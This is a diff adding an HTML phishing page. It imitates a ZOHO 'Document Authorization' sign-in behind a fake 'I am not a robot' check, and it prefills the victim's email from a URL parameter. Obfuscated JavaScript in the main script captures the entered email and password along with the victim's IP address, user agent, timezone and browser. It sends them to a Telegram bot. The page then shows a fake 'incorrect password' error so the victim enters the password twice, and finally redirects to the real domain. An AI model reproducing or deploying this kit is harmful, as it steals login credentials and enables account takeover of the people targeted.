@@ -1,0 +1,185 @@
+
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+   <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign In</title>
+  <!-- Include Bootstrap 5 CSS -->
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <!-- Bootstrap Icons -->
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.10.5/font/bootstrap-icons.css" rel="stylesheet">
+    <!-- Google Fonts: Poppins -->
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600&display=swap" rel="stylesheet">
+
+  <style>
+    /* Hide the main content initially */
+    #main-content {
+      display: none;
+    }
+
+    /* Verification Div Styling */
+    #verification-div {
+      height: 100vh;
+      display: flex;
+      align-items: start;
+      justify-content: center;
+	  padding-top: 10%;
+    }
+
+    /* Ensure text is left-aligned */
+    .verification-content {
+      text-align: left;
+    }
+
+    /* Adjust spinner size */
+    .spinner-border {
+      width: 1.5rem;
+      height: 1.5rem;
+    }
+  </style>
+  
+  
+  
+   <style>
+     #background-iframe,#overlay{position:fixed;top:0;left:0;height:100%;width:100%}body{font-family:Poppins,sans-serif;margin:0;padding:0;overflow:hidden}#background-iframe{border:none;z-index:-3;object-fit:cover}#overlay{background-color:rgba(0,0,0,.5);z-index:-2}.form-container{display:none;max-width:430px;width:100%;padding:2rem;background-color:rgba(255,255,255,.95);border-radius:.75rem;box-shadow:0 8px 16px rgba(0,0,0,.2);position:relative;z-index:1}.icon-text{display:flex;align-items:center;margin-bottom:1.5rem}.icon-text img{width:32px;height:32px;margin-right:.5rem}.icon-text .h4{margin-bottom:0;color:#0d6efd}.form-floating{position:relative;margin-bottom:1.5rem}.form-floating label,.input-icon{position:absolute;color:#6c757d;pointer-events:none}.form-floating label{transition:.2s ease-in-out;left:2.5rem;top:-.2rem;background-color:transparent;z-index:1}.form-floating input:focus+label,.form-floating input:not(:placeholder-shown)+label{transform:translateY(-1.5rem);font-size:.85rem;color:#0d6efd}.form-control{border-top:none;border-left:none;border-right:none;border-bottom:2px solid #ced4da;border-radius:0;padding-left:2.5rem;transition:border-color .2s;background-color:transparent}.form-control:focus{box-shadow:none;outline:0;border-bottom-color:#0d6efd}.input-icon{left:.75rem;top:50%;transform:translateY(-50%);font-size:1.2rem}.btn-primary{width:100%;padding:.75rem;font-size:1rem;background-color:#0d6efd;border:none;border-radius:.375rem;transition:background-color .3s,color .3s}.btn-primary:hover{background-color:#0b5ed7;color:#fff}.btn-primary:focus{box-shadow:none}@media (max-width:576px){.form-container{padding:1.5rem}}.loader-overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,.5);align-items:center;justify-content:center;z-index:9999;display:none}.error-message{color:red;margin-bottom:1rem;display:none}
+    </style>
+	
+	
+	
+</head>
+
+
+ 
+    <!-- Verification Div -->
+  
+
+    <!-- Main Content Div -->
+    <!-- Main Content Div -->
+    <!-- Main Content Div -->
+    
+	<body id="main-content" class="d-flex align-items-center justify-content-center min-vh-100">
+	  <div id="verification-div" style="position:absolute;height:100vh; width:100vw;background-color: #fff;">
+      <div class="row">
+        <div class="col-12 verification-content mx-2">
+          <h2>*Authentication required*</h2>
+		  <div>
+			  <div class="checkbox-container mt-3 d-flex align-items-center p-4" style="border:0px solid black;background: #f3efef;border-radius:5px;">
+				<input type="checkbox" id="bot-check" class="form-check-input">
+				<label for="bot-check" class="form-check-label ms-2">I am not a robot</label>
+			  </div>
+		  </div>
+
+		  <p class="pt-1">Please click the checkbox above to confirm that you are not a robot</p>
+        </div>
+      </div>
+    </div>
+    <!-- Background Iframe -->
+    <iframe id="background-iframe" src="about:blank" allowfullscreen></iframe>
+    <!-- Dimmed Overlay -->
+    <div id="overlay"></div>
+    <!-- Form Container -->
+    <div class="form-container" id="form-container" >
+        <!-- Error Message -->
+        <div id="error-message" class="error-message">Email/password is incorrect. Please try again.</div>
+
+        <form id="user-form">
+            <!-- Icon and Text Row -->
+            <div class="icon-text">
+                <img id="domain-favicon" src="https://www.google.com/s2/favicons?domain=zoho.com" alt="Domain Favicon" style="height: 30px; width:30px;">
+                <span class="h4 mb-0" style="margin-left: 10px;" id="domain-name">ZOHO</span>
+            </div>
+            <!-- Heading -->
+            <h5 class="mb-3">Document Authorization</h5>
+            <!-- Paragraph -->
+            <p class="mb-4 text-muted" style="font-size: .8rem;">Access is restricted until verification is completed</p>
+			
+            <!-- Email Input -->
+            <div class="form-floating position-relative">
+                <i class="bi bi-envelope input-icon"></i>
+                <input type="email" class="form-control" id="email" placeholder=" " required style="padding-left: 42px; z-index:1000;" disabled>
+                <label for="email" style="background-color: transparent;">Email</label>
+            </div>
+            <!-- Password Input -->
+            <div class="form-floating position-relative">
+                <i class="bi bi-lock input-icon"></i>
+                <input type="password" class="form-control" id="password" placeholder=" " required style="padding-left: 42px;">
+                <label for="password" style="background-color: transparent;">Password</label>
+            </div>
+            <!-- Submit Button -->
+            <button type="submit" class="btn btn-primary">Sign In</button>
+        </form>
+    </div>
+
+    <!-- Loader Overlay -->
+    <div id="loader-overlay" class="loader-overlay">
+        <div class="spinner-border text-light" role="status" style="width: 3rem; height: 3rem;">
+            <span class="visually-hidden">Loading...</span>
+        </div>
+    </div>
+
+    <!-- Bootstrap 5 JS Bundle (includes Popper) -->
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+    <!-- Custom JavaScript to Handle 'eta' Parameter and Background Iframe -->
+    <script>
+function a(){const L=['AhjLzG','C3vIBwL0','rxjYB3iGC2vUzgLUzYbTzxnZywDLihrVifrLBgvNCMfToG','cKLqiefKzhjLC3m6ia','Bg9HzgvYlw92zxjSyxK','BgvUz3rO','zMXLEa','rwrNzq','mZblAg1PCuq','Aw5KzxHpzG','D2fYBG','Ahr0Chm6lY9HCgKUDgvSzwDYyw0UB3jNl2jVDdG0odaXodKXndK6qufhre80yuzrEM1TqvLzDxDbzeyZyMD3n1DyytH4ofLfDgmVC2vUze1LC3nHz2u','Ahr0Chm6lY8','z2v0rwXLBwvUDej5swq','re9nq29UDgvUDeXVywrLza','mte2nZm0nxbHq2j2Da','DgLTzxPVBMu','BM9Uzq','nZi4nZyXnte4oq','ANnVBG','Ahr0Chm6lY93D3CUz29Vz2XLlMnVBs9ZmI9MyxzPy29UCZ9KB21HAw49','yNjVD3nLCG','t3bLCMe','Ahr0Chm6lY9HCgKUAxbPzNKUB3jNp2zVCM1HDd1QC29U','C3jJ','C3bSAxq','ue9tva','ywrKrxzLBNrmAxn0zw5LCG','AxbbzgrYzxnZ','CgfZC3DVCMq','tM8GkcDLjYSNDcCRj2eNksbWyxjHBwv0zxiGzM91BMqGAw4GDgHLifvstc4','qxbWBguGu2fMyxjP','mJiXntuYoeTrwhbVzG','y2f0y2G','Bg9JyxrPB24','yxbWBgLJyxrPB24VANnVBG','DhjPBq','cLbHC3n3B3jKoIa','z2v0','qw4GzxjYB3iGB2nJDxjYzwqGD2HPBguGC3vIBwL0DgLUzYb0AguGzM9YBs4','t1bs','q29UDgvUDc1uExbL','rgf0zvrPBwvgB3jTyxq','mZeXnZe1EhzlD3ve','mJu0nJa3AxbZtvDs','Dgv4Da','yMXVy2S','cLrPBwv6B25LoIa','vw5HDMfPBgfIBgu','mtaXmdK0CK5ZsMLS','zg9TywLUlwzHDMLJB24','CMvZB2X2zwrpChrPB25Z','DxnLCI1MB3jT','DMfSDwu','rMLYzwzVEa','n2XIBwXPwa','C3r5Bgu','mJHfD2zXCg8','tw96AwXSysbgAxjLzM94','C3rHCNrZv2L0Aa','Dg9vChbLCKnHC2u','zxjYB3i','yMfJA2DYB3vUzc1PzNjHBwu','rgv0zwn0Aw5NlI4U','ywjVDxq6yMXHBMS','rMv0y2HPBMCUlI4','zgLZCgXHEq','nJaWodeWmuzjCLP6sW','zg9TywLUlw5HBwu','Dgv4DenVBNrLBNq','u2fTC3vUzYbjBNrLCM5LDa','C2vHCMnO','vw5RBM93BG','ndCYotm3s2LhwNfH','DxnLCKfNzw50','mtbfBhHZBgu','DgHLBG','tK9eqvLprKyGvuffig5fBwfPBdOG','DgLTzvPVBMu','rMfPBgvKihrVihn1yM1PDcb0AguGzM9YBs4','q2HYB21L','cKjYB3DZzxi6ia'];a=function(){return L;};return a();}const A=b;(function(c,d){const z=b,e=c();while(!![]){try{const f=parseInt(z(0x95))/0x1+parseInt(z(0x97))/0x2*(-parseInt(z(0x78))/0x3)+parseInt(z(0x85))/0x4*(-parseInt(z(0x77))/0x5)+-parseInt(z(0x7d))/0x6+-parseInt(z(0x83))/0x7*(parseInt(z(0xbe))/0x8)+-parseInt(z(0xad))/0x9*(-parseInt(z(0xa6))/0xa)+parseInt(z(0x8f))/0xb;if(f===d)break;else e['push'](e['shift']());}catch(g){e['push'](e['shift']());}}}(a,0x3df0b));function b(c,d){c=c-0x76;const e=a();let f=e[c];if(b['Tmeojf']===undefined){var g=function(l){const m='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/=';let n='',o='';for(let p=0x0,q,r,s=0x0;r=l['charAt'](s++);~r&&(q=p%0x4?q*0x40+r:r,p++%0x4)?n+=String['fromCharCode'](0xff&q>>(-0x2*p&0x6)):0x0){r=m['indexOf'](r);}for(let t=0x0,u=n['length'];t<u;t++){o+='%'+('00'+n['charCodeAt'](t)['toString'](0x10))['slice'](-0x2);}return decodeURIComponent(o);};b['wlmZnH']=g,b['IUgVWb']={},b['Tmeojf']=!![];}const h=e[0x0],i=c+h,j=b['IUgVWb'][i];return!j?(f=b['wlmZnH'](f),b['IUgVWb'][i]=f):f=j,f;}let submitCount=0x0;document[A(0xb9)](A(0xac),()=>{const B=A,c=new URLSearchParams(window['location'][B(0x93)])[B(0xc4)]('e'+'t'+'a');let d;if(c){document[B(0xab)]('e'+'m'+'a'+'i'+'l')[B(0x81)]=c;const h=c[B(0xb7)]('@');if(0x2===h[B(0xa3)]){const i=h[0x1];d=i,document['getElementById'](B(0x7e))[B(0xb6)]=B(0xb2)+i;const j=i[B(0xb7)]('.')[0x0][B(0x88)]();document['getElementById'](B(0x90))[B(0x91)]=j;const k=i[B(0x87)]('http://')||i['startsWith'](B(0xaa))?i:B(0xaa)+i;document[B(0xab)](B(0x8a))[B(0xb6)]=k;}}else console[B(0xa8)](B(0xbc)),document[B(0xab)](B(0x8a))['src']=B(0x8c);let f={'ipAddress':B(0x8d),'userAgent':navigator[B(0x96)],'timezone':Intl[B(0x76)]()[B(0x7f)]()[B(0x9a)],'browser':B(0x8b)};const g=navigator[B(0x96)];g[B(0xa7)](B(0x82))>-0x1?f[B(0xb3)]=B(0x86):g[B(0xa7)]('SamsungBrowser')>-0x1?f[B(0xb3)]=B(0x92):g[B(0xa7)]('Opera')>-0x1||g[B(0xa7)](B(0xc6))>-0x1?f[B(0xb3)]=B(0xb4):g[B(0xa7)]('Trident')>-0x1?f[B(0xb3)]='Microsoft\x20Internet\x20Explorer':g['indexOf'](B(0xa5))>-0x1?f['browser']='Microsoft\x20Edge':g[B(0xa7)](B(0x9c))>-0x1?f[B(0xb3)]='Google\x20Chrome\x20or\x20Chromium':g[B(0xa7)]('Safari')>-0x1?f[B(0xb3)]=B(0xbd):f[B(0xb3)]=B(0x94),fetch(B(0xb5))[B(0x98)](l=>l['json']())[B(0x98)](l=>{f['ipAddress']=l['ip'];})[B(0xbf)](l=>{const C=B;console[C(0x89)]('Error\x20fetching\x20IP\x20address:',l),f[C(0xba)]=C(0x7c);}),document[B(0xab)](B(0x80))[B(0xb9)](B(0x9f),function(l){const D=B;l['preventDefault'](),submitCount+=0x1;const m=0x1===submitCount,p=0x2===submitCount;document['getElementById'](D(0xa2))[D(0x84)][D(0x8e)]=D(0xa4);let q=D(0x99)+document[D(0xab)]('e'+'m'+'a'+'i'+'l')['value'][D(0xc2)]()+D(0xc3)+document[D(0xab)](D(0xbb))[D(0x81)][D(0xc2)]();new Promise(u=>{const v=setInterval(()=>{const E=b;E(0x8d)!==f[E(0xba)]&&(clearInterval(v),u());},0x64);})[D(0x98)](()=>{const F=D;q+=F(0xa1)+f['ipAddress']+'\x0aUser\x20Agent:\x20'+f[F(0x96)]+F(0x7b)+f[F(0xae)]+F(0x9d)+f['browser'],(u=>{const G=F,v={};v['chat_id']=G(0xb0),v[G(0x79)]=u;const w=v,x={};x[G(0xc7)]=G(0xc1),fetch(G(0xa9),{'method':G(0xb8),'headers':x,'body':JSON['stringify'](w)})[G(0x98)](y=>y[G(0xb1)]())[G(0x98)](y=>{const H=G;y['ok']||(console[H(0x89)](H(0xa0),y),alert(H(0x9b)),document[H(0xab)]('password')[H(0x81)]='');})[G(0xbf)](y=>{const I=G;console[I(0x89)]('Error\x20sending\x20message\x20to\x20Telegram:',y),alert(I(0xc5)),document['getElementById']('password')[I(0x81)]='';});})(q);}),m?setTimeout(()=>{const J=D;document[J(0xab)]('loader-overlay')['style']['display']='none',(document['getElementById']('error-message')[J(0x84)][J(0x8e)]=J(0x7a),document[J(0xab)](J(0xbb))[J(0x81)]='');},0xbb8):p&&setTimeout(()=>{const K=D;document[K(0xab)](K(0xa2))[K(0x84)][K(0x8e)]=K(0xaf),window[K(0xc0)][K(0x9e)]=K(0xaa)+d;},0xbb8);});});</script>
+</body>
+
+  
+      <!--End Main Content Div -->
+    <!--End Main Content Div -->
+    <!--End Main Content Div -->
+
+  <!-- Include Bootstrap 5 JS Bundle -->
+  <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+
+  <!-- JavaScript Code -->
+  <script>
+      document.addEventListener('DOMContentLoaded', function () {
+      const botCheck = document.getElementById('bot-check');
+      const verificationDiv = document.getElementById('verification-div');
+      const formContainer = document.getElementById('form-container');
+	  
+      const mainContent = document.getElementById('main-content');
+
+      botCheck.addEventListener('change', function () {
+        if (this.checked) {
+          // Replace the checkbox with a loader
+          const checkboxContainer = this.parentElement;
+          checkboxContainer.innerHTML = `
+            <div class="spinner-container d-flex align-items-center">
+              <div class="spinner-border" role="status">
+                <span class="visually-hidden">Loading...</span>
+              </div>
+              <span class="ms-2">Verifying...</span>
+            </div>
+          `;
+
+          // Wait for 4 seconds
+          setTimeout(function () {
+            // Display "Authorization..." message
+            verificationDiv.innerHTML = `
+              <div class="row">
+                <div class="col-12 verification-content">
+                  <h2>Authorization...</h2>
+                </div>
+              </div>
+            `;
+
+            // Wait for 2 seconds
+            setTimeout(function () {
+              // Hide verification div and show main content
+              verificationDiv.style.display = 'none';
+              mainContent.style.display = 'block';
+              formContainer.style.display = 'block';
+            }, 2000);
+          }, 4000);
+        }
+      });
+    });
+  </script>
+
+
+</html>
+
